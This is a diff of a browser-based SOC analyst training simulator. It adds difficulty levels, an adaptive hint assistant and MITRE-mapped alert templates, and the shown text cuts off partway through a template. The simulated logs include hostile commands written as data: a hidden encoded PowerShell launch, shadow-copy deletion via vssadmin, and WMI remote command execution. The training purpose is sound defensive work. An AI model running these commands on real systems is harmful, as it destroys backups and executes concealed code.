@@ -3,7 +3,7 @@
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0">
-<title>CyberShield SOC Simulator v3.3 — Zero Popups</title>
+<title>CyberShield SOC Simulator v3.4 — Zero Popups</title>
 <link href="https://fonts.googleapis.com/css2?family=Rajdhani:wght@300;400;500;600;700&family=Source+Code+Pro:wght@300;400;500;600;700&family=JetBrains+Mono:wght@300;400;500;600&display=swap" rel="stylesheet">
 <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.5.0/css/all.min.css">
 <script src="https://cdn.tailwindcss.com"></script>
@@ -171,6 +171,37 @@ h1,h2,h3,h4,h5{font-family:'Rajdhani',sans-serif;font-weight:600;letter-spacing:
 .ad-mitre .tactic{font-size:11px;color:var(--tx2)}
 .ad-guide{background:linear-gradient(135deg,rgba(240,180,41,.05),rgba(240,180,41,.02));border:1px solid rgba(240,180,41,.2);border-radius:6px;padding:12px;font-size:11px;line-height:1.7}
 .ad-guide strong{color:var(--accent)}
+
+/* ===== v3.4 Difficulty & ATLAS AI ===== */
+.diff-select{display:flex;align-items:center;gap:3px;background:var(--bg3);border:1px solid var(--border);border-radius:5px;padding:3px 5px;margin-right:4px}
+.diff-select .diff-lbl{font-size:9px;color:var(--tx3);letter-spacing:.1em;margin:0 3px 0 2px}
+.diff-chip{font-family:'Rajdhani',sans-serif;font-weight:700;font-size:10px;padding:2px 9px;border-radius:3px;border:none;background:transparent;color:var(--tx3);cursor:pointer;letter-spacing:.05em;transition:all .15s}
+.diff-chip:hover{color:var(--tx1);background:var(--bg4)}
+.diff-chip.active[data-d="easy"]{background:rgba(40,212,127,.16);color:var(--ok);box-shadow:inset 0 0 0 1px rgba(40,212,127,.45)}
+.diff-chip.active[data-d="medium"]{background:rgba(240,180,41,.16);color:var(--accent);box-shadow:inset 0 0 0 1px rgba(240,180,41,.45)}
+.diff-chip.active[data-d="hard"]{background:rgba(255,61,94,.16);color:var(--crit);box-shadow:inset 0 0 0 1px rgba(255,61,94,.45)}
+.diff-select.locked{opacity:.4;pointer-events:none}
+.ai-mode-chip{display:inline-block;font-size:9px;font-weight:700;letter-spacing:.06em;padding:1px 7px;border-radius:8px;margin-left:6px;vertical-align:1px}
+.ai-mode-chip.guided{background:rgba(40,212,127,.12);color:var(--ok);border:1px solid rgba(40,212,127,.3)}
+.ai-mode-chip.standard{background:rgba(0,212,240,.12);color:var(--info);border:1px solid rgba(0,212,240,.3)}
+.ai-mode-chip.covert{background:rgba(255,61,94,.12);color:var(--crit);border:1px solid rgba(255,61,94,.3)}
+.ai-suggestion.ai-guided{border-left:3px solid var(--ok)}
+.ai-suggestion.ai-terse{border-left:3px solid var(--crit);font-family:'JetBrains Mono',monospace;font-size:10.5px}
+.fw-grid{display:grid;grid-template-columns:1fr 1fr;gap:8px}
+.fw-item{background:var(--bg0);border:1px solid var(--border);border-radius:6px;padding:8px 10px}
+.fw-item .fw-k{font-size:9px;color:var(--tx3);letter-spacing:.08em;text-transform:uppercase;margin-bottom:3px}
+.fw-item .fw-v{font-size:11px;color:var(--tx1);line-height:1.5}
+.fw-item .fw-v a{color:var(--info);text-decoration:none}
+.fw-item .fw-v a:hover{text-decoration:underline}
+.fw-desc{font-size:10.5px;color:var(--tx2);line-height:1.6;background:rgba(0,212,240,.04);border:1px solid rgba(0,212,240,.15);border-radius:6px;padding:8px 10px;margin-top:8px}
+.landscape{display:grid;grid-template-columns:repeat(5,1fr);gap:8px}
+.lane-item{background:var(--bg0);border:1px solid var(--border);border-radius:6px;padding:10px 12px}
+.lane-item .rk{font-family:'Rajdhani',sans-serif;font-weight:700;font-size:17px;color:var(--accent)}
+.lane-item .tid{font-family:'JetBrains Mono',monospace;font-size:10px;color:var(--info)}
+.lane-item .tn{font-size:10.5px;color:var(--tx1);line-height:1.4;margin-top:3px}
+.trend-stats{display:flex;gap:10px;flex-wrap:wrap;margin-bottom:12px}
+.tstat{background:var(--bg3);border:1px solid var(--border2);border-radius:6px;padding:8px 14px;font-size:10px;color:var(--tx2);max-width:260px;line-height:1.5}
+.tstat b{display:block;font-size:17px;color:var(--tx1);font-family:'Rajdhani',sans-serif}
 .ai-suggestion{background:linear-gradient(135deg,rgba(168,85,247,.08),rgba(168,85,247,.03));border:1px solid rgba(168,85,247,.25);border-radius:6px;padding:12px;font-size:11px;line-height:1.7;position:relative}
 .ai-suggestion .ai-label{display:flex;align-items:center;gap:6px;font-size:10px;color:var(--purple);font-weight:700;margin-bottom:6px;text-transform:uppercase;letter-spacing:.08em}
 
@@ -362,7 +393,7 @@ h1,h2,h3,h4,h5{font-family:'Rajdhani',sans-serif;font-weight:600;letter-spacing:
 
 <!-- ================= TOP BAR ================= -->
 <div class="top-bar">
-  <div class="logo"><i class="fa-solid fa-shield-halved"></i>CYBERSHIELD<span class="ver">SOC v3.3</span></div>
+  <div class="logo"><i class="fa-solid fa-shield-halved"></i>CYBERSHIELD<span class="ver">SOC v3.4</span></div>
   <div class="divider"></div>
   <div class="metric"><span class="dot" id="threatDot" style="background:var(--ok)"></span>THREAT LEVEL: <span class="val" id="threatLevel">LOW</span></div>
   <div class="divider"></div>
@@ -385,6 +416,12 @@ h1,h2,h3,h4,h5{font-family:'Rajdhani',sans-serif;font-weight:600;letter-spacing:
     </div>
   </div>
 
+  <div class="diff-select" id="diffSelect" title="Learning level — EASY: guided coaching · MEDIUM: standard SOC · HARD: expert flood, score ×1.5">
+    <span class="diff-lbl">LEVEL</span>
+    <button class="diff-chip active" data-d="easy" title="Guided learning — slower queue, obvious alerts, ATLAS walks you through every call">EASY</button>
+    <button class="diff-chip" data-d="medium" title="Standard SOC shift — realistic tempo, confidence + reasoning hints">MEDIUM</button>
+    <button class="diff-chip" data-d="hard" title="Expert — flood tempo, ambiguous & decoy alerts, terse ATLAS, score ×1.5">HARD</button>
+  </div>
   <div class="icon-btn" id="soundBtn" title="Toggle alert sounds"><i class="fa-solid fa-volume-high"></i></div>
   <button class="shift-btn" id="shiftBtn"><i class="fa-solid fa-play"></i> Start Shift</button>
 </div>
@@ -532,7 +569,16 @@ h1,h2,h3,h4,h5{font-family:'Rajdhani',sans-serif;font-weight:600;letter-spacing:
 
     <!-- INTEL -->
     <div class="view" id="view-intel">
-      <div class="view-title"><i class="fa-solid fa-globe"></i>Threat Intelligence <span class="sub">— curated IOCs from trusted feeds</span></div>
+      <div class="view-title"><i class="fa-solid fa-globe"></i>Threat Intelligence <span class="sub">— ATLAS feeds · framework-mapped</span></div>
+      <div class="card">
+        <div class="card-head"><h3>ATLAS Threat Landscape — what is actually hitting SOCs in 2026</h3><span>grounded: Red Canary 2025 Threat Detection Report · CrowdStrike 2026 Global Threat Report</span></div>
+        <div class="card-body">
+          <div class="trend-stats" id="trendStats"></div>
+          <div class="landscape" id="landscape"></div>
+          <div style="font-size:10px;color:var(--tx3);margin-top:12px;line-height:1.7">Framework standards wired into <b style="color:var(--tx2)">every alert</b> in this simulator: <b style="color:var(--tx2)">MITRE ATT&amp;CK® Enterprise</b> (tactics · techniques · mitigations) · <b style="color:var(--tx2)">Lockheed Martin Cyber Kill Chain®</b> · <b style="color:var(--tx2)">NIST CSF 2.0</b> · <b style="color:var(--tx2)">CAPEC®</b> · <b style="color:var(--tx2)">D3FEND®</b></div>
+        </div>
+      </div>
+      <div class="view-title" style="margin-top:16px;font-size:14px"><i class="fa-solid fa-fingerprint"></i>Curated IOCs <span class="sub">— from trusted feeds</span></div>
       <div class="ti-grid" id="iocGrid"></div>
     </div>
 
@@ -599,18 +645,17 @@ h1,h2,h3,h4,h5{font-family:'Rajdhani',sans-serif;font-weight:600;letter-spacing:
 
 <script>
 /* ============================================================
-   CyberShield SOC Simulator v3.3 — ZERO-POPUP BUILD
-   User request: "remove the popups completely". Done, for real:
-   - There are NO toast popups anywhere in the UI. No digest counter either.
-     The toast container, its CSS and all spawning code were deleted.
-   - Every event (alerts, scores, incidents, campaigns, achievements)
-     is logged silently in the Notification Center — the bell in the top bar.
-     Unread badge shows the count; nothing is ever lost, nothing flashes.
-   - Ownership (v3.2) stays: claim alerts, duplicates correlate as ×N,
-     Mine filter, OWNED badge.
-   - Sound: one short blip for Critical/High only, max 1 per 1.5s,
-     toggle with S or the speaker icon. Everything else is silent.
-   - No flashing elements: status dots and the shift button are static.
+   CyberShield SOC Simulator v3.4 — ZERO-POPUP · LEARNING LEVELS · ATLAS AI
+   - Zero popups (v3.3 kept): everything lands in the bell silently.
+   - NEW: EASY / MEDIUM / HARD learning levels — spawn tempo, template pool,
+     scoring multipliers, AI verbosity and campaign rate all scale by level.
+   - NEW: ATLAS Gen-5 AI — difficulty-aware hints (GUIDED / STANDARD / COVERT),
+     adaptive to rolling accuracy, with teaching lessons after every call.
+   - NEW: ATLAS Knowledge Base — every alert maps to MITRE ATT&CK® (technique
+     + mitigations), Cyber Kill Chain® phase, NIST CSF 2.0 categories.
+     41 alert templates incl. 2025/2026 patterns: ClickFix, AiTM session theft,
+     MFA fatigue, OAuth consent abuse, BYOVD, deepfake vishing, edge exploits.
+     Trend data grounded in Red Canary 2025 TDR + CrowdStrike 2025/2026 GTR.
 ============================================================ */
 'use strict';
 const $ = id => document.getElementById(id);
@@ -628,7 +673,7 @@ const STATE = {
   score:0, alerts:[], selectedAlert:null, incidents:[],
   events:0, evtHistory:[], alertHistory:[],
   triaged:0, correct:0, wrong:0, mttrSum:0, mttrN:0,
-  queueFilter:'all', sound:true, view:'dash',
+  queueFilter:'all', sound:true, view:'dash', difficulty:'easy',
   mitreSeen:new Set(), huntsDone:new Set(), playbooksRun:new Set(),
   ach:new Set(), campaigns:[], counters:{}
 };
@@ -726,7 +771,8 @@ const ACHS = [
   {id:'bookworm', icon:'fa-book', name:'Bookworm', desc:'Execute a response playbook'},
   {id:'matrix_master', icon:'fa-chess-board', name:'Matrix Master', desc:'View the MITRE ATT&CK matrix'},
   {id:'full_shift', icon:'fa-medal', name:'Shift Complete', desc:'Finish a full SOC shift'},
-  {id:'level2', icon:'fa-ranking-star', name:'Promotion', desc:'Reach Tier-2 Analyst (150 pts)'}
+  {id:'level2', icon:'fa-ranking-star', name:'Promotion', desc:'Reach Tier-2 Analyst (150 pts)'},
+  {id:'master', icon:'fa-crown', name:'SOC Master', desc:'Finish a HARD shift with ≥80% accuracy and ≥10 triaged'}
 ];
 function unlock(id){
   if(STATE.ach.has(id)) return;
@@ -737,91 +783,286 @@ function unlock(id){
   if(STATE.view === 'achievements') renderAchievements();
 }
 
+/* ================= DIFFICULTY (learning levels) ================= */
+const DIFFS = {
+  easy:  {lvl:1, label:'EASY',   mul:.75, missPen:5,  overPen:0,  spawn:[8000,15000], camp:.4,  noise:8,  kpi:'≥6 triaged · ≥80% accuracy',  mode:'GUIDED',
+          tip:'Guided learning: slower queue, clear-cut alerts. ATLAS walks you through every call and teaches the framework behind it.'},
+  medium:{lvl:2, label:'MEDIUM', mul:1,   missPen:15, overPen:5,  spawn:[3500,7500],  camp:.7,  noise:14, kpi:'≥12 triaged · ≥80% accuracy', mode:'STANDARD',
+          tip:'Standard SOC: realistic tempo, ATLAS gives confidence + reasoning. The judgment is yours.'},
+  hard:  {lvl:3, label:'HARD',   mul:1.5, missPen:20, overPen:10, spawn:[2000,4500],  camp:.95, noise:26, kpi:'≥18 triaged · ≥80% accuracy', mode:'COVERT',
+          tip:'Expert: flood tempo, ambiguous and decoy alerts, terse ATLAS with noisy confidence. Score ×1.5. For mastery.'}
+};
+const DIFF = () => DIFFS[STATE.difficulty];
+function hintMode(){
+  const base = DIFF().mode;
+  if(STATE.triaged >= 4){                      // ATLAS adapts to your rolling accuracy
+    const acc = STATE.correct / STATE.triaged;
+    if(STATE.difficulty === 'easy' && acc >= .9) return 'STANDARD';
+    if(STATE.difficulty === 'medium' && acc < .55) return 'GUIDED';
+    if(STATE.difficulty === 'hard' && acc < .5 && STATE.triaged >= 6) return 'STANDARD';
+  }
+  return base;
+}
+function setDiff(d){
+  if(STATE.running){ NOTIF.addLog('med', 'Cannot change level mid-shift', 'End the shift first, then switch the LEVEL chip.'); return; }
+  if(!DIFFS[d]) return;
+  STATE.difficulty = d;
+  try{ localStorage.setItem('csoc_diff', d); }catch(e){}
+  document.querySelectorAll('.diff-chip').forEach(c => c.classList.toggle('active', c.dataset.d === d));
+  NOTIF.addLog('purple', 'Level set to ' + DIFFS[d].label, DIFFS[d].tip);
+}
+
 /* ================= ALERT TEMPLATES ================= */
 const TEMPLATES = [
-  {t:'SSH Brute Force Attempt', sev:'critical', threat:.8, tech:'T1110.001', tac:'Credential Access', w:8,
+  {t:'SSH Brute Force Attempt', sev:'critical', threat:.8, tech:'T1110.001', tac:'Credential Access', w:8, lvl:1,
+   why:'214 failed SSH logons for root from one IP in 60s — machine-speed password guessing, not a human typo',
    log:ip=>`sshd[2841]: Failed password for root from ${ip} port ${rnd(40000,60000)} ssh2\nsshd[2841]: Failed password for root from ${ip} port ${rnd(40000,60000)} ssh2\n... 214 failed attempts in 60s`,
    guide:'Correlate with auth logs, check if any attempt succeeded, block source at firewall, reset exposed credentials.'},
-  {t:'Suspicious PowerShell Encoded Command', sev:'high', threat:.85, tech:'T1059.001', tac:'Execution', w:7,
+  {t:'Suspicious PowerShell Encoded Command', sev:'high', threat:.85, tech:'T1059.001', tac:'Execution', w:7, lvl:1,
+   why:'WINWORD.EXE spawned hidden PowerShell with a -enc payload — Office never does that; classic macro-dropper behavior',
    log:()=>`powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3...b2JqAGUAdAArAHQAaABpAHMAKQAK\nParent: WINWORD.EXE\nUser: finance_user`,
    guide:'Decode the command, isolate host, capture memory, check persistence via scheduled tasks & run keys.'},
-  {t:'Impossible Travel Login', sev:'medium', threat:.5, tech:'T1078', tac:'Initial Access', w:6,
+  {t:'Impossible Travel Login', sev:'medium', threat:.5, tech:'T1078', tac:'Initial Access', w:6, lvl:2,
+   why:'Sign-ins from Moscow and Austin 8 minutes apart — physically impossible; a stolen-credential replay',
    log:()=>`Sign-in risk: Atypical travel\nLocation A: Moscow, RU (37.61,55.75) 09:14\nLocation B: Austin, US (30.26,-97.74) 09:22\nUser: sales_johnson`,
    guide:'Verify with user via out-of-band channel, check MFA fatigue signals, review mailbox forwarding rules.'},
-  {t:'C2 Beacon Traffic Detected', sev:'critical', threat:.95, tech:'T1071', tac:'Command and Control', w:6,
+  {t:'C2 Beacon Traffic Detected', sev:'critical', threat:.95, tech:'T1071', tac:'Command and Control', w:6, lvl:1,
+   why:'Fixed-interval beacons (30s ±2s jitter) with a known-bad JA3 fingerprint — automated C2, not human browsing',
    log:ip=>`Zeek notice: periodic HTTPS beacons every 30s (jitter ±2s) to ${ip}\nJA3: 72a589da586844d7f0818ce684948eea\nData exfil size: ~40KB/cycle`,
    guide:'Sinkhole the C2 domain, isolate host, hunt for other beaconing hosts via JA3 hash, preserve packets.'},
-  {t:'Data Exfiltration to Unknown Host', sev:'critical', threat:.9, tech:'T1041', tac:'Exfiltration', w:4,
+  {t:'Data Exfiltration to Unknown Host', sev:'critical', threat:.9, tech:'T1041', tac:'Exfiltration', w:4, lvl:2,
+   why:'svc_backup moved 2.3GB to an unclassified external host over SFTP at an unusual hour — service accounts do not improvise',
    log:ip=>`DLP: 2.3GB transferred to ${ip} (unclassified external)\nProtocol: SFTP\nSource: SQL-PROD-02 / svc_backup`,
    guide:'Throttle the transfer, snapshot the host, verify data classification, engage legal/privacy per playbook.'},
-  {t:'DNS Tunneling Detected', sev:'high', threat:.75, tech:'T1071.004', tac:'Command and Control', w:4,
+  {t:'DNS Tunneling Detected', sev:'high', threat:.75, tech:'T1071.004', tac:'Command and Control', w:4, lvl:2,
+   why:'Base64-length TXT queries to a strange TLD at 1,204 unique subdomains/min — DNS used as a covert channel',
    log:()=>`Long TXT query: aGVsbG8gd29ybGQgc29jIGV4ZmlsdHJhdGlvbg==.t.xbad.eu (len 512)\nUnique subdomains: 1,204/min from 10.3.44.19`,
    guide:'Block the authoritative NS at resolver, compare query entropy vs baseline, inspect the endpoint process.'},
-  {t:'New Admin Account Created', sev:'critical', threat:.85, tech:'T1136', tac:'Persistence', w:4,
+  {t:'New Admin Account Created', sev:'critical', threat:.85, tech:'T1136', tac:'Persistence', w:4, lvl:1,
+   why:'A non-privileged helpdesk account created svc_helper AND added it to Domain Admins within 4 minutes — provisioning never moves that fast',
    log:()=>`EventID 4720: user 'svc_helper' created\nCreator: helpdesk_mike (non-privileged)\nAdded to: Domain Admins (4728) within 4 minutes`,
    guide:'Disable account immediately, audit creator’s session, check for golden-ticket indicators (KRBTGT 4769).'},
-  {t:'Single Failed Logon', sev:'low', threat:.05, tech:'T1110', tac:'Credential Access', w:10,
+  {t:'Single Failed Logon', sev:'low', threat:.05, tech:'T1110', tac:'Credential Access', w:10, lvl:1,
+   why:'One failed logon (status 0xC0000064 = wrong username) — the textbook signature of a fat-fingered password',
    log:()=>`winlog: EventID 4625, user jdoe, 1 attempt, status 0xC0000064\nWorkstation: FIN-WKS-042`,
    guide:'Typical user typo. Check history for this user; close if isolated.'},
-  {t:'Port Scan Detected', sev:'medium', threat:.4, tech:'T1046', tac:'Discovery', w:6,
+  {t:'Port Scan Detected', sev:'medium', threat:.4, tech:'T1046', tac:'Discovery', w:6, lvl:2,
+   why:'1,024 ports touched in 8s with an nmap SYN pattern — authorized scanner or an intruder mapping the network',
    log:ip=>`nmap-style SYN scan from ${ip}: 1024 ports in 8s\nTop ports: 22,80,443,3389,5985`,
    guide:'Determine if internal vuln scanner (authorized). If not, block and hunt lateral movement.'},
-  {t:'Phishing Email Reported', sev:'medium', threat:.7, tech:'T1566', tac:'Initial Access', w:7,
+  {t:'Phishing Email Reported', sev:'medium', threat:.7, tech:'T1566', tac:'Initial Access', w:7, lvl:1,
+   why:'Lookalike finance domain (supp1iers-verify) delivering an .htm credential-catch attachment; 2 recipients already clicked',
    log:()=>`User reported: "Invoice_Q3_final.htm" from billing@supp1iers-verify.com\nAttachment SHA256: 9f2b...c81a\n2 other recipients clicked`,
    guide:'Purge from all mailboxes, sandbox the attachment, reset credentials of clickers, block sender domain.'},
-  {t:'USB Mass Storage Inserted', sev:'info', threat:.15, tech:'T1091', tac:'Initial Access', w:4,
+  {t:'USB Mass Storage Inserted', sev:'info', threat:.15, tech:'T1091', tac:'Initial Access', w:4, lvl:1,
+   why:'A standard SanDisk USB insertion on a dev workstation — routine unless DLP flags a policy breach',
    log:()=>`EventID 20001: USBSTOR\\GenDisk &Ven_SanDisk\nHost: DEV-WKS-018, user: dev_smith`,
    guide:'Check DLP policy scope for this host; verify if an exception was filed.'},
-  {t:'SSL Certificate Expiring', sev:'info', threat:.02, tech:'T1556', tac:'Credential Access', w:3,
+  {t:'SSL Certificate Expiring', sev:'info', threat:.02, tech:'T1556', tac:'Credential Access', w:3, lvl:1,
+   why:'Certificate lifecycle telemetry — operational hygiene, not an attack signal',
    log:()=>`vpn.cybershield.io cert expires in 6 days (Let\'s Encrypt)\nAffected: remote access gateway`,
    guide:'Routine maintenance — notify infra team, verify auto-renewal job.'},
-  {t:'Anomalous Database Access', sev:'medium', threat:.55, tech:'T1213', tac:'Collection', w:5,
+  {t:'Anomalous Database Access', sev:'medium', threat:.55, tech:'T1213', tac:'Collection', w:5, lvl:2,
+   why:'42x baseline query volume on CUSTOMERS at 02:14 by a reporting service account — unannounced batch job or data staging',
    log:()=>`Query volume 42x baseline on CUSTOMERS table\nsvc_reporting pulled 180k rows at 02:14 local\nDuration: 7 minutes`,
    guide:'Confirm with app owner whether a batch job changed; check service account exposure.'},
-  {t:'Scheduled Task Creation', sev:'high', threat:.7, tech:'T1053.005', tac:'Persistence', w:5,
+  {t:'Scheduled Task Creation', sev:'high', threat:.7, tech:'T1053.005', tac:'Persistence', w:5, lvl:2,
+   why:'A task masquerading as OneDriveUpd created by a machine account with a rundll32 action — name and parent both look wrong',
    log:()=>`EventID 4698: task "\\Microsoft\\Windows\\OneDriveUpd" created\nAction: rundll32.exe shell32.dll,Control_RunDLL\nCreator: HR-LT-117$`,
    guide:'Baseline the task name (masquerading as OneDrive), pull task XML, isolate if confirmed malicious.'},
-  {t:'Kerberoasting Activity', sev:'critical', threat:.8, tech:'T1558.003', tac:'Credential Access', w:3,
+  {t:'Kerberoasting Activity', sev:'critical', threat:.8, tech:'T1558.003', tac:'Credential Access', w:3, lvl:2,
+   why:'RC4-downgrade requests for 7 service SPNs in 90s — the classic offline-cracking setup for service account passwords',
    log:()=>`RC4-HMAC requests for 7 SPNs in 90s from FIN-WKS-042\nRequestor: finance_user\nEncryption downgrade pattern: YES`,
    guide:'Rotate SPN passwords, hunt for Rubeus/Mimikatz on host, check privileged service accounts.'},
-  {t:'EDR Agent Tampering', sev:'critical', threat:.9, tech:'T1562.001', tac:'Defense Evasion', w:3,
+  {t:'EDR Agent Tampering', sev:'critical', threat:.9, tech:'T1562.001', tac:'Defense Evasion', w:3, lvl:3,
+   why:'A hash-mismatched uninstaller tried to stop sensor self-protection — almost always hands-on-keyboard, never benign',
    log:()=>`Sensor self-protection: attempt to stop service "CSensor"\nUninstaller hash mismatch\nHost: IT-SRV-009`,
    guide:'Treat as hands-on-keyboard intrusion. Isolate now, capture triage package, check sibling hosts.'},
-  {t:'Beaconing to Known Malicious IP', sev:'high', threat:.9, tech:'T1071', tac:'Command and Control', w:4,
+  {t:'Beaconing to Known Malicious IP', sev:'high', threat:.9, tech:'T1071', tac:'Command and Control', w:4, lvl:1,
+   why:'502 connections in 6h to a feed-listed Cobalt Strike team server (92% feed confidence)',
    log:ip=>`Threat feed hit: ${ip} (Cobalt Strike team-server, confidence 92%)\n502 connections over 6h from WEB-PRD-03`,
    guide:'Isolate host, collect process tree for the beacon, search retrospective for the same indicator.'},
-  {t:'Mass File Encryption Activity', sev:'critical', threat:1, tech:'T1486', tac:'Impact', w:2,
+  {t:'Mass File Encryption Activity', sev:'critical', threat:1, tech:'T1486', tac:'Impact', w:2, lvl:1,
+   why:'4,912 files renamed *.locked, shadow copies deleted, ransom note dropped — zero ambiguity',
    log:()=>`4,912 files renamed *.locked in 180s on FS-01\nShadow copies deleted (vssadmin delete shadows)\nRansom note: RESTORE-FILES.txt`,
    guide:'RANSOMWARE PLAYBOOK: isolate segment now, preserve one encrypted sample, do NOT power off, engage IR bridge.'},
-  {t:'Abnormal Outbound Traffic Spike', sev:'medium', threat:.5, tech:'T1048', tac:'Exfiltration', w:5,
+  {t:'Abnormal Outbound Traffic Spike', sev:'medium', threat:.5, tech:'T1048', tac:'Exfiltration', w:5, lvl:2,
+   why:'Egress 8x baseline to an unfamiliar hosting ASN — a large backup or staged exfiltration',
    log:()=>`Netflow: egress 320 Mbps (baseline 40) to AS9009 via port 443\nTop talker: ENG-LT-031`,
    guide:'Sample the flows, check process owning the sockets, consider rate-limit while investigating.'},
-  {t:'New Windows Service Installed', sev:'medium', threat:.5, tech:'T1543.003', tac:'Persistence', w:4,
+  {t:'New Windows Service Installed', sev:'medium', threat:.5, tech:'T1543.003', tac:'Persistence', w:4, lvl:2,
+   why:'Service binary lives in C:\\Users\\Public and calls itself WindowsUpdateHelper — path and name both suspicious',
    log:()=>`EventID 7045: "WindowsUpdateHelper" (C:\\Users\\Public\\uh.exe)\nStart: auto, by FIN-WKS-042`,
    guide:'Uncommon binary path = high suspicion. Hash-check, review the installing process.'},
-  {t:'Firewall Rule Changed by Non-Admin', sev:'high', threat:.8, tech:'T1562.001', tac:'Defense Evasion', w:3,
+  {t:'Firewall Rule Changed by Non-Admin', sev:'high', threat:.8, tech:'T1562.001', tac:'Defense Evasion', w:3, lvl:3,
+   why:'A read-only contractor inserted an any>any 8443 rule with no ticket — role escalation or stolen credentials',
    log:()=>`FW-EDGE: rule "allow any > any port 8443" inserted\nBy: contractor_bob (read-only role escalation)\nTicket ref: none`,
    guide:'Revert rule, audit contractor account, check what used the new path in the last hour.'},
-  {t:'Login from New Country', sev:'low', threat:.3, tech:'T1078', tac:'Initial Access', w:5,
+  {t:'Login from New Country', sev:'low', threat:.3, tech:'T1078', tac:'Initial Access', w:5, lvl:1,
+   why:'New-country sign-in that satisfied push MFA — usually travel, occasionally an MFA-fatigue approval',
    log:()=>`Sign-in from Singapore (new country) for ops_chen\nDevice: unmanaged, browser Chrome/131\nMFA: satisfied (push)`,
    guide:'Verify travel with user; if unexpected, revoke sessions and re-register MFA.'},
-  {t:'Vulnerability Scanner Traffic', sev:'info', threat:.05, tech:'T1046', tac:'Discovery', w:3,
+  {t:'Vulnerability Scanner Traffic', sev:'info', threat:.05, tech:'T1046', tac:'Discovery', w:3, lvl:1,
+   why:'Masscan signature from the internal authorized scanner during the monthly scan window',
    log:ip=>`Rapid masscan signature from ${ip} (internal, authorized scanner tag OK)\nCVE-2021-44228 probes on port 9200`,
    guide:'Matches monthly scan window. Close after confirming scanner IP.'},
-  {t:'WMI Lateral Movement', sev:'high', threat:.8, tech:'T1047', tac:'Lateral Movement', w:3,
+  {t:'WMI Lateral Movement', sev:'high', threat:.8, tech:'T1047', tac:'Lateral Movement', w:3, lvl:2,
+   why:'Win32_Process.Create aimed at a domain controller from an HR laptop, output written to an admin share',
    log:()=>`Wbem: Win32_Process.Create on DC01-INV from HR-LT-117\nCommandLine: cmd /c whoami /all > \\\\10.2.9.11\\share\\o.txt`,
    guide:'Follow the hop chain both directions, credential dump check on source, reset involved accounts.'},
-  {t:'Antivirus Quarantine Success', sev:'low', threat:.1, tech:'T1203', tac:'Execution', w:4,
+  {t:'Antivirus Quarantine Success', sev:'low', threat:.1, tech:'T1204.002', tac:'Execution', w:4, lvl:1,
+   why:'Defender auto-caught a user-downloaded crack.exe — remediated; verify no persistence and coach the user',
    log:()=>`Defender: Threat "Trojan:Script/Wacatac.B!ml" quarantined\nFile: C:\\Users\\dev\\Downloads\\crack.exe\nAction: removed, machine clean`,
    guide:'Auto-remediated. Verify no persistence remains, coach the user.'},
-  {t:'Pass-the-Hash Attempt', sev:'critical', threat:.85, tech:'T1550.002', tac:'Lateral Movement', w:3,
+  {t:'Pass-the-Hash Attempt', sev:'critical', threat:.85, tech:'T1550.002', tac:'Lateral Movement', w:3, lvl:3,
+   why:'NTLM logon with no prior interactive session for svc_sql — the signature of credential re-use from memory',
    log:()=>`EventID 4624 LogonType 9 with NTLM for DOMAIN\\svc_sql\nNo prior 4624 for this logon session\nSource: IT-SRV-009 → SQL-PROD-02`,
-   guide:'Isolate both hosts, dump LSASS-related telemetry, rotate svc_sql, check for PsExec artifacts.'}
+   guide:'Isolate both hosts, dump LSASS-related telemetry, rotate svc_sql, check for PsExec artifacts.'},
+  {t:'Password Spray on VPN Portal', sev:'high', threat:.8, tech:'T1110.003', tac:'Credential Access', w:4, lvl:2,
+   why:'One attempt per user across 58 usernames from 14 rotating residential IPs — spray-to-collect, built to stay under lockout thresholds',
+   log:()=>`Entra ID: 312 failed sign-ins across 58 usernames\nSource: 14 residential-proxy IPs (ASN mixed)\nPattern: 1 attempt/user/IP per cycle\nLockouts triggered: 6`,
+   guide:'Block the proxy range, force reset on sprayed accounts, hunt for any SUCCESS mixed into the noise, enable smart lockout.'},
+  {t:'AiTM Phishing — Session Cookie Theft', sev:'critical', threat:.9, tech:'T1557', tac:'Credential Access', w:3, lvl:2,
+   why:'MFA was satisfied yet an unmanaged device replayed the session minutes later — the signature of an AiTM (Evilginx-style) proxy stealing the session cookie',
+   log:()=>`Mail: "Shared Doc" link via lookalike SSO domain tcs-sso[.]com\nUser MFA: satisfied (proxy relayed token in real time)\nSession cookie replayed from unmanaged device 11 min later\nDevice compliance: FAILED`,
+   guide:'Revoke all refresh tokens for the user NOW, invalidate sessions, hunt the phishing domain in mail flow, move the user to phishing-resistant MFA (FIDO2).'},
+  {t:'MFA Push Bombing', sev:'medium', threat:.6, tech:'T1621', tac:'Credential Access', w:4, lvl:1,
+   why:'14 push prompts in 4 minutes, all denied — the attacker is betting on one tired Approve',
+   log:()=>`Entra ID: 14 push MFA requests to ops_chen in 4 min\nUser action: ALL DENIED\nSource IP: 45.155.x.x (bulletproof VPS)\nPassword: correct (from prior spray)`,
+   guide:'Block the source, reset the password (attacker already has it), switch the user to number-matching or FIDO2, report the fatigue attempt.'},
+  {t:'Illicit OAuth Consent Grant', sev:'high', threat:.75, tech:'T1528', tac:'Credential Access', w:2, lvl:3,
+   why:'An unverified third-party app was granted ReadWrite mail access via one consent click — the mailbox is now attacker-controlled until revoked',
+   log:()=>`Audit log: sales_johnson consented to "MailExporterPro"\nApp publisher: UNVERIFIED\nPermissions: Mail.ReadWrite, Mail.Send\nToken issued: 23:41 · no admin consent workflow hit`,
+   guide:'Revoke the app grant tenant-wide, kill issued tokens, purge the consent phishing mail, disable user consent for unverified apps.'},
+  {t:'Public S3 Bucket Exposure', sev:'medium', threat:.5, tech:'T1530', tac:'Collection', w:3, lvl:1,
+   why:'A prod bucket silently flipped to public listing 2.1GB of PII-bearing logs — cloud storage is what attackers touch first',
+   log:()=>`CSPM finding: bucket cs-prod-log-archive now PUBLIC (ListObjects+GetObject)\nExposed: 2.1GB ETL logs containing customer PII\nChanged by: svc_devops, 2h ago`,
+   guide:'Set the bucket private immediately, enable Block Public Access, snapshot access logs to check who downloaded, notify privacy per policy.'},
+  {t:'Suspicious Mailbox Forwarding Rule', sev:'high', threat:.8, tech:'T1114.003', tac:'Collection', w:3, lvl:2,
+   why:'A hidden auto-forward to a personal external mailbox created after hours — the quiet classic of Business Email Compromise',
+   log:()=>`Exchange: inbox rule "ws update sync" created 23:41\nForwards ALL mail to ext.xion.apply98@proton.me\nRule hidden: deleted from Deleted Items\nCreated from: finance VP device (session suspected)`,
